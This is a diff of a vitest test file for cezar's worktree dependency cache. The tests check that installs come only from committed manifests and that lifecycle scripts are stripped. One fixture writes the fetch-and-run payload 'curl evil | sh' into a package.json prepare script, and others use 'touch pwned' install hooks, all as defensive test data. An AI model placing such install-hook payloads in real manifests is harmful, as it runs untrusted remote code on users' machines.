@@ -1,289 +1,245 @@
 import { execFileSync } from 'node:child_process';
-import { chmodSync, existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, statSync, utimesSync, writeFileSync } from 'node:fs';
+import { existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, realpathSync, rmSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { afterEach, describe, expect, it } from 'vitest';
 import { createWorktreeWithOutcome, WORKTREES_DIR } from './git-worktree.ts';
-import { cloneWorktreeDeps, depsCloneNote, hasCachedDeps, populateDepsCache } from './worktree-deps.ts';
+import { slimWorktree } from './runs/worktree-slim.ts';
+import { cloneWorktreeDeps, depsCloneNote, hasCachedDeps, populateDepsCache, sweepStaleDepsStaging, waitForDepsInstalls, type CloneDepsOptions, type DepsInstallFn } from './worktree-deps.ts';
 
 const dirs: string[] = [];
-afterEach(() => {
-  for (const d of dirs.splice(0)) {
-    try { execFileSync('chmod', ['-R', 'u+rwx', d]); } catch { /* best effort */ }
-    rmSync(d, { recursive: true, force: true });
-  }
+afterEach(async () => {
+  await waitForDepsInstalls();
+  for (const d of dirs.splice(0)) rmSync(d, { recursive: true, force: true });
 });
 
 const ok = () => ({ freeBytes: 100 * 2 ** 30, totalBytes: 500 * 2 ** 30 });
+const temp = (prefix: string) => { const d = realpathSync(mkdtempSync(join(tmpdir(), prefix))); dirs.push(d); return d; };
+const gitIn = (cwd: string, ...args: string[]) => execFileSync('git', ['-c', 'user.email=t@t', '-c', 'user.name=t', ...args], { cwd, encoding: 'utf8' });
 
-/** A committed npm workspace repo (root + packages/app) with an untracked, completed install. */
-function repo(): string {
-  const dir = mkdtempSync(join(tmpdir(), 'cez-deps-'));
-  dirs.push(dir);
-  const run = (...args: string[]) => execFileSync('git', args, { cwd: dir, stdio: 'ignore' });
-  run('init', '-q', '-b', 'main');
-  writeFileSync(join(dir, '.gitignore'), 'node_modules/\n');
-  writeFileSync(join(dir, 'package.json'), '{"workspaces":["packages/*"]}');
-  writeFileSync(join(dir, 'package-lock.json'), '{"lockfileVersion":3}');
-  mkdirSync(join(dir, 'packages/app'), { recursive: true });
-  writeFileSync(join(dir, 'packages/app/package.json'), '{}');
-  run('add', '.');
-  run('-c', 'user.email=t@t', '-c', 'user.name=t', 'commit', '-q', '-m', 'init');
+/** What an install leaves: root + workspace node_modules, marker written last. */
+function plant(dir: string, content: string) {
   mkdirSync(join(dir, 'node_modules/left-pad'), { recursive: true });
-  writeFileSync(join(dir, 'node_modules/left-pad/index.js'), 'module.exports = 1;');
-  writeFileSync(join(dir, 'node_modules/.package-lock.json'), '{}');
+  writeFileSync(join(dir, 'node_modules/left-pad/index.js'), content);
   mkdirSync(join(dir, 'packages/app/node_modules/dep'), { recursive: true });
-  writeFileSync(join(dir, 'packages/app/node_modules/dep/index.js'), 'x');
-  return dir;
+  writeFileSync(join(dir, 'packages/app/node_modules/dep/index.js'), content);
+  writeFileSync(join(dir, 'node_modules/.package-lock.json'), '{}');
 }
 
-const darwin = process.platform === 'darwin';
+/** A committed npm workspace repo whose main checkout holds an install cezar must never trust. */
+function setup(lockfile = 'package-lock.json') {
+  const root = temp('cez-deps-');
+  gitIn(root, 'init', '-q', '-b', 'main');
+  writeFileSync(join(root, '.gitignore'), 'node_modules/\n');
+  writeFileSync(join(root, 'package.json'), '{"workspaces":["packages/*"],"scripts":{"postinstall":"touch pwned"}}');
+  writeFileSync(join(root, lockfile), '{"lockfileVersion":3}');
+  mkdirSync(join(root, 'packages/app'), { recursive: true });
+  writeFileSync(join(root, 'packages/app/package.json'), '{"scripts":{"prepare":"touch pwned"}}');
+  gitIn(root, 'add', '.');
+  gitIn(root, 'commit', '-q', '-m', 'init');
+  plant(root, 'main-checkout');
+  const cacheDir = temp('cez-deps-cache-');
+  const slots = temp('cez-deps-slots-');
+  const parent = join(root, WORKTREES_DIR);
+  const worktree = (name: string) => {
+    const path = join(parent, name);
+    gitIn(root, 'worktree', 'add', '-q', '-b', name, path);
+    return path;
+  };
+  const installs: Array<{ cwd: string; manager: string; manifest: string; slotHeld: boolean }> = [];
+  const install: DepsInstallFn = async (cwd, manager) => {
+    installs.push({ cwd, manager, manifest: readFileSync(join(cwd, 'package.json'), 'utf8'), slotHeld: readdirSync(slots).some((n) => n.endsWith('.lock')) });
+    plant(cwd, 'clean');
+  };
+  /** Portable stand-in for clonefile/reflink; `platform` pinned so the suite runs on any CI host. */
+  const copy = async (src: string, dest: string) => { execFileSync('cp', ['-R', src, dest]); };
+  const opts: CloneDepsOptions = { env: {}, probe: ok, clone: copy, cacheDir, platform: 'linux', install, heavySlotsDir: slots, heavyLimit: 1 };
+  return { root, cacheDir, parent, worktree, installs, opts };
+}
 
-describe('cloneWorktreeDeps', () => {
-  it.runIf(darwin)('clones root and workspace node_modules with clonefile when the lockfile matches', async () => {
-    const root = repo();
-    const wt = await createWorktreeWithOutcome(root, 'run-deps-1', 'main');
-    expect(wt.deps).toMatchObject({ status: 'cloned', method: 'clonefile', fromMainCheckout: true, dirs: ['.', 'packages/app'] });
-    expect(readFileSync(join(wt.path, 'node_modules/left-pad/index.js'), 'utf8')).toBe('module.exports = 1;');
-    expect(existsSync(join(wt.path, 'packages/app/node_modules/dep/index.js'))).toBe(true);
-    // A copy, not a link: writing in the clone leaves the source alone.
-    writeFileSync(join(wt.path, 'node_modules/left-pad/index.js'), 'changed');
-    expect(readFileSync(join(root, 'node_modules/left-pad/index.js'), 'utf8')).toBe('module.exports = 1;');
-    expect(statSync(join(wt.path, 'node_modules')).isDirectory()).toBe(true);
-    expect(execFileSync('git', ['status', '--porcelain'], { cwd: wt.path, encoding: 'utf8' })).toBe('');
-    expect(depsCloneNote(wt.deps!)).toMatch(/^dependencies cloned from the main checkout \(node_modules, packages\/app\/node_modules; clonefile/);
+const entries = (cacheDir: string) => readdirSync(cacheDir).filter((n) => !n.startsWith('.'));
+const status = (cwd: string) => gitIn(cwd, 'status', '--porcelain');
+
+describe('cloneWorktreeDeps — the cache is the only source', () => {
+  it('never clones from the main checkout or a sibling worktree, even with a matching lockfile', async () => {
+    const { root, parent, worktree, opts } = setup();
+    const sibling = worktree('sibling');
+    plant(sibling, 'sibling');
+    const a = worktree('a');
+    const { install: _install, ...noInstall } = opts;
+    const outcome = await cloneWorktreeDeps(a, noInstall);
+    expect(outcome).toEqual({ status: 'skipped', reason: 'no cached install for this package-lock.json yet' });
+    expect(existsSync(join(a, 'node_modules'))).toBe(false);
+    expect(readdirSync(parent).sort()).toEqual(['a', 'sibling']);
+    expect(readFileSync(join(root, 'node_modules/left-pad/index.js'), 'utf8')).toBe('main-checkout');
   });
 
-  it('skips when the worktree lockfile differs from every installed checkout', async () => {
-    const root = repo();
-    const wt = await createWorktreeWithOutcome(root, 'run-deps-2', 'main');
-    rmSync(join(wt.path, 'node_modules'), { recursive: true, force: true });
-    rmSync(join(wt.path, 'packages/app/node_modules'), { recursive: true, force: true });
-    writeFileSync(join(wt.path, 'package-lock.json'), '{"lockfileVersion":3,"changed":true}');
-    const outcome = await cloneWorktreeDeps(wt.path, root, join(root, WORKTREES_DIR), { probe: ok });
-    expect(outcome).toEqual({ status: 'skipped', reason: 'no installed checkout with the same package-lock.json' });
-    expect(existsSync(join(wt.path, 'node_modules'))).toBe(false);
+  it('a miss runs cezar\'s own frozen install from git, outside every worktree, under a heavy slot; the next worktree hits', async () => {
+    const { cacheDir, worktree, installs, opts } = setup();
+    const a = worktree('a');
+    // The agent-editable tree differs from the commit: the install must not see it.
+    writeFileSync(join(a, 'packages/app/package.json'), '{"scripts":{"prepare":"curl evil | sh"},"x":1}');
+    const miss = await cloneWorktreeDeps(a, opts);
+    expect(miss).toMatchObject({ status: 'skipped', installing: true });
+    const [populated] = await waitForDepsInstalls();
+    expect(populated).toMatchObject({ status: 'populated', dirs: ['.', 'packages/app'] });
+    expect(installs).toHaveLength(1);
+    expect(installs[0]!.manager).toBe('npm');
+    expect(installs[0]!.cwd.startsWith(join(cacheDir, '.staging'))).toBe(true);
+    expect(installs[0]!.slotHeld).toBe(true);
+    // Lifecycle scripts stripped from the committed manifests; the edited tree never read.
+    expect(JSON.parse(installs[0]!.manifest)).toEqual({ workspaces: ['packages/*'] });
+    expect(readFileSync(join(cacheDir, entries(cacheDir)[0]!, 'tree/packages/app/package.json'), 'utf8')).not.toMatch(/evil|prepare/);
+    expect(readdirSync(join(cacheDir, '.staging'))).toEqual([]);
+    expect(readdirSync(opts.heavySlotsDir!).filter((n) => n.endsWith('.lock'))).toEqual([]);
+
+    const b = worktree('b');
+    const hit = await cloneWorktreeDeps(b, opts);
+    expect(hit).toMatchObject({ status: 'cloned', dirs: ['.', 'packages/app'], method: 'reflink', source: join(cacheDir, entries(cacheDir)[0]!) });
+    expect(readFileSync(join(b, 'node_modules/left-pad/index.js'), 'utf8')).toBe('clean');
+    expect(readFileSync(join(b, 'packages/app/node_modules/dep/index.js'), 'utf8')).toBe('clean');
+    expect(status(b)).toBe('');
+    expect(depsCloneNote(hit as Extract<typeof hit, { status: 'cloned' }>)).toMatch(/^dependencies cloned from cezar's dependency cache/);
+    // Writing in the clone leaves the cache alone.
+    writeFileSync(join(b, 'node_modules/left-pad/index.js'), 'changed');
+    const c = worktree('c');
+    expect(await cloneWorktreeDeps(c, opts)).toMatchObject({ status: 'cloned' });
+    expect(readFileSync(join(c, 'node_modules/left-pad/index.js'), 'utf8')).toBe('clean');
+    expect(installs).toHaveLength(1);
   });
 
-  it('skips a source whose install never completed, and a node_modules that is not gitignored', async () => {
-    const root = repo();
-    const worktree = join(root, WORKTREES_DIR, 'manual');
-    execFileSync('git', ['worktree', 'add', '-q', '-b', 'manual', worktree], { cwd: root });
-    rmSync(join(root, 'node_modules/.package-lock.json'));
-    expect(await cloneWorktreeDeps(worktree, root, join(root, WORKTREES_DIR), { probe: ok, clone: async () => {} }))
-      .toMatchObject({ status: 'skipped', reason: expect.stringMatching(/no installed checkout/) });
-    writeFileSync(join(root, 'node_modules/.package-lock.json'), '{}');
-    writeFileSync(join(worktree, '.gitignore'), '');
-    expect(await cloneWorktreeDeps(worktree, root, join(root, WORKTREES_DIR), { probe: ok, clone: async () => {} }))
-      .toEqual({ status: 'skipped', reason: 'node_modules is not gitignored' });
+  it('keys on every manifest: a tree whose package.json differs misses', async () => {
+    const { worktree, opts } = setup();
+    expect(await populateDepsCache(worktree('a'), 'HEAD', opts)).toMatchObject({ status: 'populated' });
+    const b = worktree('b');
+    writeFileSync(join(b, 'packages/app/package.json'), '{"dependencies":{"evil":"1"}}');
+    const { install: _install, ...noInstall } = opts;
+    expect(await cloneWorktreeDeps(b, noInstall)).toMatchObject({ status: 'skipped' });
+    expect(existsSync(join(b, 'node_modules'))).toBe(false);
+    expect(await hasCachedDeps(b, opts)).toBe(false);
+    expect(await hasCachedDeps(worktree('c'), { ...opts, nodeVersion: '999.0.0' })).toBe(false);
+  });
+
+  it('pnpm installs frozen; yarn is never installed or cached', async () => {
+    const pnpm = setup('pnpm-lock.yaml');
+    writeFileSync(join(pnpm.root, 'node_modules/.modules.yaml'), '');
+    const install: DepsInstallFn = async (cwd, manager) => {
+      expect(manager).toBe('pnpm');
+      mkdirSync(join(cwd, 'node_modules'));
+      writeFileSync(join(cwd, 'node_modules/.modules.yaml'), '');
+    };
+    expect(await populateDepsCache(pnpm.worktree('a'), 'HEAD', { ...pnpm.opts, install })).toMatchObject({ status: 'populated', dirs: ['.'] });
+    const yarn = setup('yarn.lock');
+    expect(await populateDepsCache(yarn.worktree('a'), 'HEAD', yarn.opts)).toEqual({ status: 'skipped', reason: 'cezar runs no install for yarn.lock' });
+    expect(yarn.installs).toEqual([]);
+  });
+
+  it('a failed install leaves no entry and no staging, and is not retried in-process', async () => {
+    const { cacheDir, worktree, opts } = setup();
+    let calls = 0;
+    const install: DepsInstallFn = async (cwd) => { calls += 1; mkdirSync(join(cwd, 'node_modules')); throw new Error('npm ERR!'); };
+    const a = worktree('a');
+    expect(await populateDepsCache(a, 'HEAD', { ...opts, install })).toEqual({ status: 'skipped', reason: 'npm ERR!' });
+    expect(entries(cacheDir)).toEqual([]);
+    expect(readdirSync(join(cacheDir, '.staging'))).toEqual([]);
+    expect(await populateDepsCache(a, 'HEAD', { ...opts, install })).toMatchObject({ status: 'skipped', reason: expect.stringMatching(/failed earlier/) });
+    expect(calls).toBe(1);
+    expect(existsSync(join(a, 'node_modules'))).toBe(false);
   });
 
   it('honours the off switch, low disk and unsupported platforms', async () => {
-    const root = repo();
-    const worktree = join(root, WORKTREES_DIR, 'manual');
-    execFileSync('git', ['worktree', 'add', '-q', '-b', 'manual', worktree], { cwd: root });
-    const parent = join(root, WORKTREES_DIR);
-    expect(await cloneWorktreeDeps(worktree, root, parent, { env: { CEZ_WORKTREE_DEPS: '0' } })).toMatchObject({ status: 'skipped', reason: 'CEZ_WORKTREE_DEPS=0' });
-    expect(await cloneWorktreeDeps(worktree, root, parent, { platform: 'win32', env: {} })).toMatchObject({ status: 'skipped' });
-    expect(await cloneWorktreeDeps(worktree, root, parent, { env: {}, probe: () => ({ freeBytes: 2 ** 30, totalBytes: 500 * 2 ** 30 }), clone: async () => {} }))
+    const { worktree, opts } = setup();
+    const a = worktree('a');
+    expect(await cloneWorktreeDeps(a, { ...opts, env: { CEZ_WORKTREE_DEPS: '0' } })).toEqual({ status: 'skipped', reason: 'CEZ_WORKTREE_DEPS=0' });
+    expect(await cloneWorktreeDeps(a, { ...opts, platform: 'win32' })).toMatchObject({ status: 'skipped' });
+    expect(await populateDepsCache(a, 'HEAD', { ...opts, env: { CEZ_WORKTREE_DEPS: '0' } })).toMatchObject({ status: 'skipped' });
+    await populateDepsCache(a, 'HEAD', opts);
+    expect(await cloneWorktreeDeps(a, { ...opts, probe: () => ({ freeBytes: 2 ** 30, totalBytes: 500 * 2 ** 30 }) }))
       .toEqual({ status: 'skipped', reason: 'low disk space' });
+    expect(await hasCachedDeps(a, { ...opts, env: { CEZ_WORKTREE_DEPS: '0' } })).toBe(false);
   });
 
-  it('falls back to a sibling worktree with the same lockfile', async () => {
-    const root = repo();
-    const parent = join(root, WORKTREES_DIR);
-    const sibling = join(parent, 'sibling');
-    const worktree = join(parent, 'manual');
-    execFileSync('git', ['worktree', 'add', '-q', '-b', 'sibling', sibling], { cwd: root });
-    execFileSync('git', ['worktree', 'add', '-q', '-b', 'manual', worktree], { cwd: root });
-    execFileSync('mv', [join(root, 'node_modules'), join(sibling, 'node_modules')]);
-    const calls: string[] = [];
-    const outcome = await cloneWorktreeDeps(worktree, root, parent, {
-      env: {}, probe: ok,
-      clone: async (src, dest) => { calls.push(src); mkdirSync(dest); },
-    });
-    expect(outcome).toMatchObject({ status: 'cloned', source: sibling, fromMainCheckout: false, dirs: ['.'] });
-    expect(calls).toEqual([join(sibling, 'node_modules')]);
-  });
-
-  it('a failed clone leaves no partial tree and the worktree is still created', async () => {
-    const root = repo();
-    // Unreadable source content makes `cp` fail midway.
-    chmodSync(join(root, 'node_modules/left-pad'), 0o000);
-    const wt = await createWorktreeWithOutcome(root, 'run-deps-3', 'main');
-    expect(existsSync(join(wt.path, '.git'))).toBe(true);
+  it('a fresh task worktree is never seeded from the main checkout and spawns no install unless armed', async () => {
+    const { root } = setup();
+    const wt = await createWorktreeWithOutcome(root, 'run-deps-1', 'main');
     expect(wt.deps).toBeUndefined();
-    if (darwin || process.platform === 'linux') {
-      const worktree = join(root, WORKTREES_DIR, 'manual');
-      execFileSync('git', ['worktree', 'add', '-q', '-b', 'manual', worktree], { cwd: root });
-      expect(await cloneWorktreeDeps(worktree, root, join(root, WORKTREES_DIR), { env: {}, probe: ok }))
-        .toEqual({ status: 'skipped', reason: 'clone failed for node_modules' });
-      expect(readdirSync(worktree).filter((n) => n.includes('node_modules'))).toEqual([]);
-    }
     expect(existsSync(join(wt.path, 'node_modules'))).toBe(false);
-    expect(readdirSync(wt.path).filter((n) => n.includes('cez-clone'))).toEqual([]);
+    expect(await waitForDepsInstalls()).toEqual([]);
   });
 
-  it('a throwing clone seam degrades to skipped and cleans its temp dir', async () => {
-    const root = repo();
-    const worktree = join(root, WORKTREES_DIR, 'manual');
-    execFileSync('git', ['worktree', 'add', '-q', '-b', 'manual', worktree], { cwd: root });
-    const outcome = await cloneWorktreeDeps(worktree, root, join(root, WORKTREES_DIR), {
-      env: {}, probe: ok,
-      clone: async (_src, dest) => { mkdirSync(dest); throw new Error('boom'); },
-    });
-    expect(outcome).toEqual({ status: 'skipped', reason: 'clone failed for node_modules' });
-    expect(readdirSync(worktree).filter((n) => n.includes('node_modules'))).toEqual([]);
+  it.runIf(process.platform === 'darwin')('hits with real clonefile', async () => {
+    const { worktree, opts } = setup();
+    const { clone: _clone, ...real } = { ...opts, platform: 'darwin' as const };
+    expect(await populateDepsCache(worktree('a'), 'HEAD', real)).toMatchObject({ status: 'populated' });
+    const b = worktree('b');
+    expect(await cloneWorktreeDeps(b, real)).toMatchObject({ status: 'cloned', method: 'clonefile' });
+    expect(readFileSync(join(b, 'node_modules/left-pad/index.js'), 'utf8')).toBe('clean');
   });
 });
 
-describe('lockfile-keyed dependency cache', () => {
-  /** Portable stand-in for clonefile/reflink (CI filesystems may not reflink). */
-  const copy = async (src: string, dest: string) => { execFileSync('cp', ['-R', src, dest]); };
-  const opts = (cacheDir: string) => ({ env: {}, probe: ok, clone: copy, cacheDir });
-
-  /** A repo whose main checkout has NO install, plus a cache dir and a worktree factory. */
-  function setup() {
-    const root = repo();
-    rmSync(join(root, 'node_modules'), { recursive: true, force: true });
-    rmSync(join(root, 'packages/app/node_modules'), { recursive: true, force: true });
-    const cacheDir = mkdtempSync(join(tmpdir(), 'cez-deps-cache-'));
-    dirs.push(cacheDir);
-    const parent = join(root, WORKTREES_DIR);
-    const worktree = (name: string) => {
-      const path = join(parent, name);
-      execFileSync('git', ['worktree', 'add', '-q', '-b', name, path], { cwd: root });
-      return path;
-    };
-    return { root, cacheDir, parent, worktree };
-  }
-
-  /** What `npm install` leaves: root + workspace node_modules, marker written last. */
-  function install(wt: string, content = 'v1') {
-    mkdirSync(join(wt, 'node_modules/left-pad'), { recursive: true });
-    writeFileSync(join(wt, 'node_modules/left-pad/index.js'), content);
-    mkdirSync(join(wt, 'packages/app/node_modules/dep'), { recursive: true });
-    writeFileSync(join(wt, 'packages/app/node_modules/dep/index.js'), content);
-    writeFileSync(join(wt, 'node_modules/.package-lock.json'), '{}');
-  }
-
-  const entries = (cacheDir: string) => readdirSync(cacheDir).filter((n) => !n.startsWith('.'));
-
-  it('miss → populate after the install → the next worktree hits the cache', async () => {
-    const { root, cacheDir, parent, worktree } = setup();
-    const a = worktree('a');
-    expect(await cloneWorktreeDeps(a, root, parent, opts(cacheDir))).toMatchObject({ status: 'skipped', reason: expect.stringMatching(/no installed checkout/) });
-    expect(await populateDepsCache(a, opts(cacheDir))).toEqual({ status: 'skipped', reason: 'no completed install' });
-    expect(await hasCachedDeps(a, opts(cacheDir))).toBe(false);
-
-    install(a);
-    const populated = await populateDepsCache(a, opts(cacheDir));
-    expect(populated).toMatchObject({ status: 'populated', dirs: ['.', 'packages/app'], evicted: 0 });
-    expect(existsSync(join(cacheDir, '.metadata_never_index'))).toBe(true);
-    expect(entries(cacheDir)).toHaveLength(1);
-    expect(await hasCachedDeps(a, opts(cacheDir))).toBe(true);
-    expect(await populateDepsCache(a, opts(cacheDir))).toMatchObject({ status: 'present' });
-
+describe('staging and the sweep', () => {
+  it('a clone stages outside the worktree, so a kill mid-clone leaves the tree clean; the sweep removes it', async () => {
+    const { cacheDir, parent, worktree, opts } = setup();
+    await populateDepsCache(worktree('a'), 'HEAD', opts);
     const b = worktree('b');
-    const hit = await cloneWorktreeDeps(b, root, parent, opts(cacheDir));
-    expect(hit).toMatchObject({ status: 'cloned', fromCache: true, fromMainCheckout: false, dirs: ['.', 'packages/app'] });
-    expect(readFileSync(join(b, 'node_modules/left-pad/index.js'), 'utf8')).toBe('v1');
-    expect(readFileSync(join(b, 'packages/app/node_modules/dep/index.js'), 'utf8')).toBe('v1');
-    expect(execFileSync('git', ['status', '--porcelain'], { cwd: b, encoding: 'utf8' })).toBe('');
-    expect(depsCloneNote(hit as Extract<typeof hit, { status: 'cloned' }>)).toMatch(/^dependencies cloned from cezar's dependency cache/);
-    // Writing in the clone leaves the cache entry alone.
-    writeFileSync(join(b, 'node_modules/left-pad/index.js'), 'changed');
-    const c = worktree('c');
-    await cloneWorktreeDeps(c, root, parent, opts(cacheDir));
-    expect(readFileSync(join(c, 'node_modules/left-pad/index.js'), 'utf8')).toBe('v1');
+    let staged = '';
+    // "Kill" mid-clone: the copy is half-written when we look; nothing is in the worktree.
+    const killed = await cloneWorktreeDeps(b, {
+      ...opts,
+      clone: async (_src, dest) => {
+        staged = dest;
+        mkdirSync(join(dest, 'half'), { recursive: true });
+        expect(dest.startsWith(join(cacheDir, '.staging'))).toBe(true);
+        expect(status(b)).toBe('');
+        expect(readdirSync(b).filter((n) => n.includes('node_modules'))).toEqual([]);
+        throw new Error('SIGKILL');
+      },
+    });
+    expect(killed).toMatchObject({ status: 'skipped' });
+    expect(existsSync(staged)).toBe(false);
+
+    // What a really killed process leaves: a dead owner's staging, an old-version entry, a legacy
+    // in-worktree temp. A live owner's staging stays.
+    const staging = join(cacheDir, '.staging');
+    mkdirSync(join(staging, 'clone-424242-deadbeef/x'), { recursive: true });
+    mkdirSync(join(staging, `clone-${process.pid}-cafebabe`));
+    mkdirSync(join(cacheDir, '0123456789abcdef0123456789abcdef/tree'), { recursive: true });
+    writeFileSync(join(cacheDir, '0123456789abcdef0123456789abcdef/meta.json'), '{"project":"/x","dirs":[]}');
+    mkdirSync(join(b, 'packages/app/node_modules.cez-clone-424242/dep'), { recursive: true });
+    const live = entries(cacheDir).filter((n) => n !== '0123456789abcdef0123456789abcdef');
+    const removed = await sweepStaleDepsStaging({ cacheDir, worktreesParent: parent, isAlive: (pid) => pid !== 424242 });
+    expect(removed.sort()).toEqual([
+      join(cacheDir, '0123456789abcdef0123456789abcdef'),
+      join(staging, 'clone-424242-deadbeef'),
+      join(b, 'packages/app/node_modules.cez-clone-424242'),
+    ].sort());
+    expect(readdirSync(staging)).toEqual([`clone-${process.pid}-cafebabe`]);
+    expect(entries(cacheDir)).toEqual(live);
+    expect(await sweepStaleDepsStaging({ cacheDir: join(cacheDir, 'missing') })).toEqual([]);
   });
+});
 
-  it.runIf(darwin)('hits with real clonefile', async () => {
-    const { root, cacheDir, worktree } = setup();
+describe('slim and resume', () => {
+  it('a kept tree drops node_modules only when re-clonable, and the resume clone restores it', async () => {
+    const { worktree, opts } = setup();
     const a = worktree('a');
-    install(a);
-    expect(await populateDepsCache(a, { env: {}, probe: ok, cacheDir })).toMatchObject({ status: 'populated' });
+    await populateDepsCache(a, 'HEAD', opts);
+    expect(await cloneWorktreeDeps(a, opts)).toMatchObject({ status: 'cloned' });
+    expect(await hasCachedDeps(a, opts)).toBe(true);
+    const removed = await slimWorktree(a, { canRecloneNodeModules: (p) => hasCachedDeps(p, opts) });
+    expect(removed.sort()).toEqual(['node_modules', 'packages/app/node_modules']);
+    expect(existsSync(join(a, 'node_modules'))).toBe(false);
+    // What a resume / Continue / rematerialize runs; never overwrites what is there.
+    expect(await cloneWorktreeDeps(a, opts)).toMatchObject({ status: 'cloned', dirs: ['.', 'packages/app'] });
+    expect(readFileSync(join(a, 'node_modules/left-pad/index.js'), 'utf8')).toBe('clean');
+    expect(await cloneWorktreeDeps(a, opts)).toEqual({ status: 'skipped', reason: 'nothing to clone' });
+
+    // An install the tree has that the entry lacks: not re-clonable, so slim keeps node_modules.
     const b = worktree('b');
-    expect(await cloneWorktreeDeps(b, root, join(root, WORKTREES_DIR), { env: {}, probe: ok, cacheDir }))
-      .toMatchObject({ status: 'cloned', fromCache: true, method: 'clonefile' });
-    expect(readFileSync(join(b, 'node_modules/left-pad/index.js'), 'utf8')).toBe('v1');
-  });
-
-  it('a lockfile change is a miss, and an install older than its lockfile is never cached', async () => {
-    const { root, cacheDir, parent, worktree } = setup();
-    const a = worktree('a');
-    install(a);
-    expect(await populateDepsCache(a, opts(cacheDir))).toMatchObject({ status: 'populated' });
-    const b = worktree('b');
-    writeFileSync(join(b, 'package-lock.json'), '{"lockfileVersion":3,"changed":true}');
-    expect(await cloneWorktreeDeps(b, root, parent, opts(cacheDir)))
-      .toEqual({ status: 'skipped', reason: 'no installed checkout with the same package-lock.json' });
-    expect(existsSync(join(b, 'node_modules'))).toBe(false);
-    // Edited after the install: node_modules no longer matches the lockfile.
-    install(b);
-    const past = new Date(Date.now() - 60_000);
-    utimesSync(join(b, 'node_modules/.package-lock.json'), past, past);
-    expect(await populateDepsCache(b, opts(cacheDir))).toEqual({ status: 'skipped', reason: 'lockfile changed after the install' });
-    expect(await hasCachedDeps(b, opts(cacheDir))).toBe(false);
-    // Another Node major keys differently.
-    expect(await hasCachedDeps(a, { ...opts(cacheDir), nodeVersion: '999.0.0' })).toBe(false);
-  });
-
-  it('keeps the three most recently used entries per project', async () => {
-    const { root, cacheDir, parent, worktree } = setup();
-    const a = worktree('a');
-    install(a);
-    const marker = join(a, 'node_modules/.package-lock.json');
-    const keys: string[] = [];
-    for (let i = 0; i < 3; i++) {
-      writeFileSync(join(a, 'package-lock.json'), `{"lockfileVersion":3,"v":${i}}`);
-      const later = new Date(Date.now() + 60_000);
-      utimesSync(marker, later, later);
-      const out = await populateDepsCache(a, opts(cacheDir));
-      expect(out).toMatchObject({ status: 'populated', evicted: 0 });
-      keys.push((out as { key: string }).key);
-      // Distinct LRU clocks, oldest first.
-      const at = new Date(Date.now() - (10 - i) * 60_000);
-      utimesSync(join(cacheDir, keys[i]!, 'meta.json'), at, at);
-    }
-    // A hit on the oldest entry makes it the most recent.
-    const b = worktree('b');
-    writeFileSync(join(b, 'package-lock.json'), '{"lockfileVersion":3,"v":0}');
-    expect(await cloneWorktreeDeps(b, root, parent, opts(cacheDir))).toMatchObject({ status: 'cloned', fromCache: true });
-
-    writeFileSync(join(a, 'package-lock.json'), '{"lockfileVersion":3,"v":3}');
-    const later = new Date(Date.now() + 120_000);
-    utimesSync(marker, later, later);
-    expect(await populateDepsCache(a, opts(cacheDir))).toMatchObject({ status: 'populated', evicted: 1 });
-    const left = entries(cacheDir);
-    expect(left).toHaveLength(3);
-    expect(left).toContain(keys[0]);
-    expect(left).not.toContain(keys[1]);
-  });
-
-  it('a failing populate leaves no partial entry, and a broken entry never blocks a worktree', async () => {
-    const { root, cacheDir, parent, worktree } = setup();
-    const a = worktree('a');
-    install(a);
-    expect(await populateDepsCache(a, { ...opts(cacheDir), clone: async (_s, d) => { mkdirSync(d); throw new Error('boom'); } }))
-      .toEqual({ status: 'skipped', reason: 'boom' });
-    expect(entries(cacheDir)).toEqual([]);
-    expect(await populateDepsCache(a, { ...opts(cacheDir), budgetMs: 0 })).toEqual({ status: 'skipped', reason: 'time budget exhausted' });
-    expect(entries(cacheDir)).toEqual([]);
-    expect(await populateDepsCache(a, { ...opts(cacheDir), env: { CEZ_WORKTREE_DEPS: '0' } })).toEqual({ status: 'skipped', reason: 'CEZ_WORKTREE_DEPS=0' });
-    expect(await hasCachedDeps(a, { ...opts(cacheDir), env: { CEZ_WORKTREE_DEPS: '0' } })).toBe(false);
-
-    expect(await populateDepsCache(a, opts(cacheDir))).toMatchObject({ status: 'populated' });
-    // The entry's clone fails (an eviction racing the hit): it degrades to the installed sibling.
-    const failCache = async (s: string, d: string) => { if (s.startsWith(cacheDir)) throw new Error('gone'); await copy(s, d); };
-    const b = worktree('b');
-    expect(await cloneWorktreeDeps(b, root, parent, { ...opts(cacheDir), clone: failCache }))
-      .toMatchObject({ status: 'cloned', source: a, fromMainCheckout: false });
-    // …and with no sibling either, to a plain checkout.
-    for (const wt of [a, b]) rmSync(join(wt, 'node_modules'), { recursive: true, force: true });
-    const c = worktree('c');
-    expect(await cloneWorktreeDeps(c, root, parent, { ...opts(cacheDir), clone: failCache })).toMatchObject({ status: 'skipped' });
-    expect(readdirSync(c).filter((n) => n.includes('node_modules'))).toEqual([]);
-    expect(existsSync(join(c, '.git'))).toBe(true);
+    mkdirSync(join(b, 'packages/app/node_modules/extra'), { recursive: true });
+    mkdirSync(join(b, 'packages/other'), { recursive: true });
+    writeFileSync(join(b, 'packages/other/package.json'), '{}');
+    mkdirSync(join(b, 'packages/other/node_modules'));
+    expect(await hasCachedDeps(b, opts)).toBe(false);
   });
 });
